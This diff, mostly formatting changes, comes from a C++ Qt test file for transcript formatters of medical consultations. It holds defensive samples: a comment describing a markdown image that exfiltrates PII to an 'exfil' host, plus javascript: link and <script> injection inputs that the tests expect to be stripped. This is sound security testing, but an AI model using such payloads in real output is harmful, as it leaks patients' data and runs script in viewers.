@@ -6,14 +6,14 @@
  *            segmentos vazios, múltiplos segmentos, metadados JSON.
  */
 
-#include <QtTest>
-#include <QJsonDocument>
-#include <QJsonObject>
-#include <QJsonArray>
+#include "foundation/segmento_transcricao.hpp"
+#include "utils/formatador_json.hpp"
 #include "utils/formatador_markdown.hpp"
 #include "utils/formatador_srt.hpp"
-#include "utils/formatador_json.hpp"
-#include "foundation/segmento_transcricao.hpp"
+#include <QJsonArray>
+#include <QJsonDocument>
+#include <QJsonObject>
+#include <QtTest>
 
 class TestFormatadores : public QObject {
     Q_OBJECT
@@ -22,34 +22,34 @@ private:
     // Segmentos de teste reutilizáveis
     static QVector<SegmentoTranscricao> segUnico() {
         SegmentoTranscricao seg;
-        seg.ts_ms      = 0;
+        seg.ts_ms = 0;
         seg.falante_id = "MÉDICO";
-        seg.texto      = "Bom dia, como está se sentindo?";
-        seg.confianca  = 0.9f;
+        seg.texto = "Bom dia, como está se sentindo?";
+        seg.confianca = 0.9f;
         return {seg};
     }
     static QVector<SegmentoTranscricao> segDuplo() {
         SegmentoTranscricao s1;
-        s1.ts_ms      = 0;
+        s1.ts_ms = 0;
         s1.falante_id = "MÉDICO";
-        s1.texto      = "Bom dia, como está?";
-        s1.confianca  = 0.9f;
+        s1.texto = "Bom dia, como está?";
+        s1.confianca = 0.9f;
 
         SegmentoTranscricao s2;
-        s2.ts_ms      = 3000;
+        s2.ts_ms = 3000;
         s2.falante_id = "PACIENTE 1";
-        s2.texto      = "Estou com dor de cabeça.";
-        s2.confianca  = 0.9f;
+        s2.texto = "Estou com dor de cabeça.";
+        s2.confianca = 0.9f;
 
         return {s1, s2};
     }
     // Helper: cria um SegmentoTranscricao simples
     static SegmentoTranscricao makeSeg(int64_t ts, const QString& falante, const QString& texto) {
         SegmentoTranscricao s;
-        s.ts_ms      = ts;
+        s.ts_ms = ts;
         s.falante_id = falante;
-        s.texto      = texto;
-        s.confianca  = 0.9f;
+        s.texto = texto;
+        s.confianca = 0.9f;
         return s;
     }
 
@@ -111,7 +111,7 @@ private slots:
         FormatadorMarkdown fmt;
         QString result = fmt.formatar(segDuplo(), {}, "T");
         // MÉDICO deve aparecer antes de PACIENTE 1
-        int posMedico   = result.indexOf("MÉDICO");
+        int posMedico = result.indexOf("MÉDICO");
         int posPaciente = result.indexOf("PACIENTE 1");
         QVERIFY(posMedico < posPaciente);
     }
@@ -160,8 +160,8 @@ private slots:
     // ![x](http://exfil/?d=PII) dispara requisição GET ao renderizar (exfil de PII).
     void tdd_formatadorMarkdownNomeSemLink() {
         FormatadorMarkdown fmt;
-        SegmentoTranscricao seg = makeSeg(0, "[HACKER](javascript:alert(1))",
-                                          "Paciente relata dor.");
+        SegmentoTranscricao seg =
+            makeSeg(0, "[HACKER](javascript:alert(1))", "Paciente relata dor.");
         QString saida = fmt.formatar({seg}, {}, "Consulta");
 
         // Política: nenhum esquema executável deve sobreviver na saída renderizável.
@@ -174,8 +174,7 @@ private slots:
     // (CommonMark com raw-HTML, viewers Qt rich text) interpretam <script>.
     void tdd_formatadorMarkdownTextoSemHtmlEmbutido() {
         FormatadorMarkdown fmt;
-        SegmentoTranscricao seg = makeSeg(0, "MÉDICO",
-                                          "<script>x=1</script> diagnóstico");
+        SegmentoTranscricao seg = makeSeg(0, "MÉDICO", "<script>x=1</script> diagnóstico");
         QString saida = fmt.formatar({seg}, {}, "Consulta");
 
         QVERIFY2(!saida.contains("<script>"),
@@ -188,12 +187,9 @@ private slots:
     // truncar em C-strings ou mascarar conteúdo em viewers).
     void tdd_formatadorMarkdownControleChars() {
         FormatadorMarkdown fmt;
-        QString textoComControle = QStringLiteral("abc")
-                                       + QChar(u'\x00')   // NUL
-                                       + QStringLiteral("def")
-                                       + QChar(u'\x01')   // SOH
-                                       + QStringLiteral("ghi")
-                                       + QChar(u'\x1F');  // US (unit separator)
+        QString textoComControle = QStringLiteral("abc") + QChar(u'\x00')    // NUL
+                                   + QStringLiteral("def") + QChar(u'\x01')  // SOH
+                                   + QStringLiteral("ghi") + QChar(u'\x1F'); // US (unit separator)
         SegmentoTranscricao seg = makeSeg(0, "MÉDICO", textoComControle);
 
         // 1) Não pode crashar / lançar ao formatar entrada hostil — se lançar,
@@ -201,12 +197,9 @@ private slots:
         QString saida = fmt.formatar({seg}, {}, "Consulta");
 
         // 2) Não deve emitir os bytes de controle crus na saída.
-        QVERIFY2(!saida.contains(QChar(u'\x00')),
-                 "Saída contém NUL bruto (CWE-116)");
-        QVERIFY2(!saida.contains(QChar(u'\x01')),
-                 "Saída contém SOH bruto (CWE-116)");
-        QVERIFY2(!saida.contains(QChar(u'\x1F')),
-                 "Saída contém US bruto (CWE-116)");
+        QVERIFY2(!saida.contains(QChar(u'\x00')), "Saída contém NUL bruto (CWE-116)");
+        QVERIFY2(!saida.contains(QChar(u'\x01')), "Saída contém SOH bruto (CWE-116)");
+        QVERIFY2(!saida.contains(QChar(u'\x1F')), "Saída contém US bruto (CWE-116)");
     }
 
     // ═══════════════════════════════════════════════════════════════════════
@@ -365,7 +358,8 @@ private slots:
         QCOMPARE(arr.size(), 2);
         QCOMPARE(arr[0].toObject()["falante"].toString(), QString("MÉDICO"));
         QCOMPARE(arr[1].toObject()["falante"].toString(), QString("PACIENTE 1"));
-        QCOMPARE(static_cast<int64_t>(arr[1].toObject()["timestamp_ms"].toInteger()), int64_t(3000));
+        QCOMPARE(static_cast<int64_t>(arr[1].toObject()["timestamp_ms"].toInteger()),
+                 int64_t(3000));
     }
 
     void tdd_JSONOrdemPreservada() {
